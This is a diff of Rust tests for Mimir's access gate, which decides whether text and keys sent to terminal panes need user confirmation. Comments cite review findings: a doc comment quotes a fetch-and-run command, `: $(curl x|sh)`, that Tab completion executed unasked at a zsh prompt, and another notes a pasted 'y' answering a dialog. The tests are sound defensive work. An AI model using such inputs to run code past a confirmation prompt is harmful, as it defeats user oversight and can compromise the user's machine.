@@ -16,10 +16,12 @@ use std::time::Duration;
 
 use mimir_core::access::{
     AccessSettings, Carried, ClientInfo, Confirmation, Executor, Gate, Offer, Refusal, Reply, Role,
-    Service, Verdict, BRACKETED_PASTE, SHELL_PROMPT,
+    Service, Verdict, SHELL_PROMPT,
 };
 use mimir_core::audit::{AuditEntry, AuditError, AuditOutcome, AuditSink};
-use mimir_proto::control::{Change, Levels, NamedKey, PaneInfo, RefusalCode, ServerMessage, Tool};
+use mimir_proto::control::{
+    Change, Level, Levels, NamedKey, PaneInfo, RefusalCode, ServerMessage, Tool,
+};
 use mimir_proto::{AgentKind, AgentState, PaneAgent, PaneId};
 
 const ID: u64 = 7;
@@ -305,45 +307,69 @@ async fn an_answer_that_would_last_is_not_believed_and_the_next_text_is_asked_ag
 }
 
 #[tokio::test]
-async fn text_at_a_proven_prompt_is_written_unasked_and_the_log_says_why() {
+async fn text_at_a_proven_prompt_goes_in_unasked_as_a_paste_and_the_log_says_why() {
     let setup = setup();
     shell_waits(&setup, Some(true));
-    takes_pasted_text(&setup, Some(false));
+    takes_pasted_text(&setup, Some(true));
 
     assert!(is_done(&call(&setup, text(2, "cargo test")).await));
 
     assert_eq!(asked(&setup), 0);
-    assert_eq!(carried(&setup), [text(2, "cargo test")]);
+    assert!(carried(&setup).is_empty(), "never as keys");
+    assert_eq!(pasted(&setup), [(2, "cargo test".to_owned())]);
     assert_eq!(last_allowed_by(&setup).as_deref(), Some(SHELL_PROMPT));
+
+    // A shell that marks no paste would take the text as keys: asked.
+    for bracketed in [Some(false), None] {
+        takes_pasted_text(&setup, bracketed);
+        let before = asked(&setup);
+        assert!(is_done(&call(&setup, text(2, "cargo test")).await));
+        assert_eq!(asked(&setup), before + 1, "{bracketed:?}");
+        assert_eq!(last_allowed_by(&setup), None);
+    }
 }
 
+/// Finding P3 of the fifth review: an inline dialog of a program Mimir does
+/// not know as an agent has the mode for pasted text on, and "y" in a paste
+/// answers it. Before, that mode alone let the text in unasked.
 #[tokio::test]
-async fn text_for_a_program_that_takes_pasted_text_goes_as_pasted_text_unasked() {
+async fn that_a_program_takes_pasted_text_lets_nothing_in_unasked() {
     let setup = setup();
-    // Not at a shell's prompt, or nobody can tell: the program asked for
-    // pasted text to be marked.
+    takes_pasted_text(&setup, Some(true));
+    user_answers(&setup, Verdict::Refuse);
     for waits in [Some(false), None] {
         shell_waits(&setup, waits);
-        takes_pasted_text(&setup, Some(true));
-        assert!(is_done(&call(&setup, text(3, "fix the test")).await));
-        assert_eq!(last_allowed_by(&setup).as_deref(), Some(BRACKETED_PASTE));
+        let before = asked(&setup);
+        let answer = call(&setup, text(3, "y")).await;
+        assert_eq!(code_of(&answer), RefusalCode::NotConfirmed, "{waits:?}");
+        assert_eq!(asked(&setup), before + 1, "{waits:?}");
     }
-    // No question, and never the way of keys: only as pasted text.
-    assert_eq!(asked(&setup), 0);
-    assert!(carried(&setup).is_empty());
-    assert_eq!(
-        pasted(&setup),
-        [
-            (3, "fix the test".to_owned()),
-            (3, "fix the test".to_owned())
-        ]
-    );
-    // Pasted text comes first also at a prompt: it cannot be taken for
-    // keys whatever runs there.
+    assert!(pasted(&setup).is_empty() && carried(&setup).is_empty());
+}
+
+/// Finding P1 of the fifth review: at a zsh prompt `: $(curl x|sh)` as text
+/// and then Tab ran the command, both unasked and without Enter; completion
+/// functions run in every shell. Which keys go in unasked at a prompt is a
+/// list of its own, and Tab is not on it, whatever is proven.
+#[tokio::test]
+async fn tab_asks_at_a_proven_prompt_too_and_only_keys_that_move_or_edit_do_not() {
+    let setup = setup();
     shell_waits(&setup, Some(true));
-    assert!(is_done(&call(&setup, text(3, "ls")).await));
-    assert_eq!(last_allowed_by(&setup).as_deref(), Some(BRACKETED_PASTE));
-    assert_eq!(pasted(&setup).len(), 3);
+    takes_pasted_text(&setup, Some(true));
+    for named in NamedKey::ALL {
+        if named.level() != Level::Write {
+            continue;
+        }
+        let tab = matches!(named, NamedKey::Tab | NamedKey::ShiftTab);
+        assert_eq!(named.is_inert_at_a_prompt(), !tab, "{named:?}");
+        let before = asked(&setup);
+        assert!(is_done(&call(&setup, key(1, named)).await));
+        assert_eq!(asked(&setup) > before, tab, "{named:?}");
+    }
+    assert_eq!(offers(&setup), [Offer::Once, Offer::Once]);
+    // A tab in a text is the same key: no text of level 3.
+    assert_eq!(text(1, "ls\t").level(), Level::Run);
+    assert_eq!(text(1, "ls").level(), Level::Write);
 }
 
 #[tokio::test]
@@ -415,6 +441,10 @@ impl Executor for CannotPaste {
     fn alternate_screen(&self, _pane: u64) -> Reply<'_, Option<bool>> {
         Box::pin(async { Some(false) })
     }
+
+    fn shell_waits(&self, _pane: u64) -> Reply<'_, Option<bool>> {
+        Box::pin(async { Some(true) })
+    }
 }
 
 #[tokio::test]
@@ -472,13 +502,14 @@ async fn pasted_text_is_no_proof_where_an_agent_runs_or_the_program_has_the_alte
     assert!(offers(&setup).iter().all(|offer| *offer == Offer::Once));
     assert!(pasted(&setup).is_empty() && carried(&setup).is_empty());
 
-    // The agent of another pane changes nothing for this one: here it is
-    // proven, and the text goes as pasted text unasked.
+    // The agent of another pane changes nothing for this one: here the
+    // shell waits, and the text goes as pasted text unasked.
+    shell_waits(&setup, Some(true));
     let before = asked(&setup);
     assert!(is_done(&call(&setup, text(3, "fix the test")).await));
     assert_eq!(asked(&setup), before);
     assert_eq!(pasted(&setup), [(3, "fix the test".to_owned())]);
-    assert_eq!(last_allowed_by(&setup).as_deref(), Some(BRACKETED_PASTE));
+    assert_eq!(last_allowed_by(&setup).as_deref(), Some(SHELL_PROMPT));
 }
 
 /// Before the window has told the gate the agents, it cannot be said that
@@ -503,7 +534,7 @@ async fn pasted_text_is_asked_while_the_agents_of_the_panes_are_not_known() {
         window,
         log,
     };
-    shell_waits(&setup, Some(false));
+    shell_waits(&setup, Some(true));
     takes_pasted_text(&setup, Some(true));
     user_answers(&setup, Verdict::Refuse);
     let answer = call(&setup, text(1, "y")).await;
